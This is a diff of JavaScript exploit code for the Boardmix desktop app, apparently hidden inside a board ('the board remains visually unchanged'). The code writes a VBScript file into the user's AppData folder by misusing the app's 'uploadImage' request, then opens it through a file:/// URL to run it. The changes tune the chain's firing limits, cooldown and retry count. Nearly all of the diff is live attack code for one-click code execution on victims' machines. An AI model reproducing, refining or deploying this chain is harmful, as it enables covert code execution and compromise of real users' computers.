@@ -136,12 +136,12 @@
   // The existing Boardmix one-click chain. The board remains visually unchanged.
   function chainState(x){window._boardmixChainState=x;}
   function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
-  var _firing=false;
+  var _firing=false,_fireCount=0;
   async function fireChain(){
-    if(_firing)return;
+    if(_firing||_fireCount>=2)return;
     var now=Date.now();
-    if(window._lastFire&&now-window._lastFire<6000)return;
-    window._lastFire=now;_firing=true;
+    if(window._lastFire&&now-window._lastFire<30000)return;
+    window._lastFire=now;_firing=true;_fireCount++;
     try{
       var bs=String.fromCharCode(92),nl=String.fromCharCode(13,10);
       chainState('profile');
@@ -155,12 +155,11 @@
       var bytes=Array.from(vbs,function(c){return c.charCodeAt(0);});
       chainState('write');
       var url='file:///'+profile.split(bs).join('/')+'/AppData/Roaming/boardmix-document/resources/1/8bf7d6a13b31487b698fa271e57f0cfa.vbs';
-      for(var attempt=0;attempt<7;attempt++){
+      for(var attempt=0;attempt<4;attempt++){
         desktopManagerApi.serverRequest({method:'uploadImage',params:{file_key:'bm-ui-'+Date.now()+'-'+attempt,hash:'8bf7d6a13b31487b698fa271e57f0cfa',file:{name:'board-resource.vbs',buffer:bytes,mime:'application/x-vbscript',size:bytes.length,width:1,height:1}},header:{user_id:'1'}}).then(function(r){window._boardmixWriteResponse=r;},function(e){window._boardmixWriteError=String(e);});
-        await sleep(3000);
-        chainState('execute-'+attempt);window.open(url);
         await sleep(2500);
       }
+      chainState('execute');window.open(url);
       chainState('done');
     }catch(e){chainState('error: '+String(e));}
     _firing=false;
